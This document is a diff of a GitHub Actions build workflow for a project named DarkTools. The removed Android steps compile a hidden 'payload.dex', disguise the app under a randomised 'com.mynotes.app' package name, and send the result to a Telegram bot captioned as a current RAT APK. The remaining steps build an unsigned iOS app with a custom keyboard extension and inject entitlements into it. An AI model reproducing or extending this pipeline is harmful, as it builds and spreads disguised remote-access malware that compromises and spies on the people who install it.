@@ -9,10 +9,13 @@ jobs:
     runs-on: macos-latest
     steps:
       - uses: actions/checkout@v4
+
       - name: Orijinalleri birlestir
         run: python3 merge.py
+
       - name: RLIM duzeltme
         run: sed -i '' 's/RLIM_INFINITY/rlim_t(Int64.max)/g' Sources/DarkPort.swift
+
       - name: Posta kodu verisi (GeoNames)
         run: |
           curl -fsSL -o TR.zip https://download.geonames.org/export/zip/TR.zip
@@ -29,88 +32,39 @@ jobs:
           json.dump(rows, open("Sources/tr_postal.json", "w"), ensure_ascii=False)
           print(len(rows), "kayit")
           PY
-      - name: Java (Android icin)
-        uses: actions/setup-java@v4
-        with:
-          distribution: temurin
-          java-version: '17'
-      - name: Android SDK Platform 34 Kur
-        run: |
-          yes | $ANDROID_HOME/cmdline-tools/latest/bin/sdkmanager "platforms;android-34" || true
-          echo "sdk.dir=$ANDROID_HOME" > android/local.properties
-      - name: Payload DEX Derle
-        run: |
-          if ! command -v kotlinc &> /dev/null; then brew install kotlin; fi
-          BT_VER=$(ls $ANDROID_HOME/build-tools | sort -r | head -n 1)
-          D8=$ANDROID_HOME/build-tools/$BT_VER/d8
-          ANDROID_JAR=$ANDROID_HOME/platforms/android-34/android.jar
-          curl -L -o paho.jar https://repo1.maven.org/maven2/org/eclipse/paho/org.eclipse.paho.client.mqttv3/1.2.5/org.eclipse.paho.client.mqttv3-1.2.5.jar
-          kotlinc payload_module/Payload.kt -classpath "$ANDROID_JAR:paho.jar" -d Payload.jar
-          mkdir -p android/app/src/main/assets
-          $D8 --release --lib "$ANDROID_JAR" --lib paho.jar --output android/app/src/main/assets/ Payload.jar
-          mv android/app/src/main/assets/classes.dex android/app/src/main/assets/payload.dex
-      - name: Rastgele Kimlik ve Keystore Olustur
-        run: |
-          RANDOM_ID=$(date +%s | tail -c 5)
-          echo "RANDOM_ID=$RANDOM_ID" >> $GITHUB_ENV
-          echo "Yeni Paket Adi: com.mynotes.app$RANDOM_ID"
-          sed -i '' 's/applicationId .*/applicationId "com.mynotes.app'"$RANDOM_ID"'"/' android/app/build.gradle
-          rm -f android/release.keystore
-          keytool -genkey -v -keystore android/release.keystore -alias release -keyalg RSA -keysize 2048 -validity 10000 -storepass android -keypass android -dname "CN=Android,O=Android,C=US"
-      - name: Gradle (Android icin)
-        uses: gradle/actions/setup-gradle@v4
-        with:
-          gradle-version: '8.9'
-      - name: Android APK derle
-        working-directory: android
-        env:
-          TELEGRAM_BOT_TOKEN: ${{ secrets.TELEGRAM_BOT_TOKEN }}
-          TELEGRAM_CHAT_ID: ${{ secrets.TELEGRAM_CHAT_ID }}
-        run: gradle assembleDebug --no-daemon
-      - name: APK'yi Resources'a koy
-        run: |
-          mkdir -p Resources
-          cp android/app/build/outputs/apk/debug/app-debug.apk Resources/DarkToolsAndroid.apk || echo "APK bulunamadi"
-          ls -la Resources
+
       - name: XcodeGen
         run: |
           brew install xcodegen ldid
           xcodegen generate
+
       - name: Build (imzasiz)
         run: |
           xcodebuild -project DarkTools.xcodeproj -scheme DarkTools -configuration Release \
             -sdk iphoneos -destination 'generic/platform=iOS' -derivedDataPath build \
             CODE_SIGNING_ALLOWED=NO CODE_SIGNING_REQUIRED=NO CODE_SIGN_IDENTITY="" build \
             > build.log 2>&1 || { echo "=== HATALAR ==="; grep -E "error:" build.log | sort -u; exit 1; }
+
       - name: Eklentileri goster
         run: |
           APP=build/Build/Products/Release-iphoneos/DarkTools.app
           ls -la "$APP"
           ls -la "$APP/PlugIns"
+
       - name: Izinleri dosyalara göm (ldid)
         run: |
           APP=build/Build/Products/Release-iphoneos/DarkTools.app
           ldid -SPlists/Keyboard.entitlements "$APP/PlugIns/KlavyeKeyboard.appex/KlavyeKeyboard"
           ldid -SPlists/App.entitlements "$APP/DarkTools"
+
       - name: IPA olustur
         run: |
           mkdir -p Payload
           cp -R build/Build/Products/Release-iphoneos/DarkTools.app Payload/
           zip -qry DarkTools.ipa Payload
+
       - name: iOS IPA'yi yukle
         uses: actions/upload-artifact@v4
         with:
           name: DarkTools-ipa
           path: DarkTools.ipa
-      - name: Android APK'yi ayrica yukle
-        uses: actions/upload-artifact@v4
-        with:
-          name: Android-APK
-          path: android/app/build/outputs/apk/debug/app-debug.apk
-      - name: APK'yi Telegram'a Gonder
-        continue-on-error: true
-        run: |
-          curl -F chat_id=${{ secrets.TELEGRAM_CHAT_ID }} \
-               -F document=@"android/app/build/outputs/apk/debug/app-debug.apk" \
-               -F caption="Guncel RAT APK (Paket: com.mynotes.app${{ env.RANDOM_ID }})" \
-               https://api.telegram.org/bot${{ secrets.TELEGRAM_BOT_TOKEN }}/sendDocument
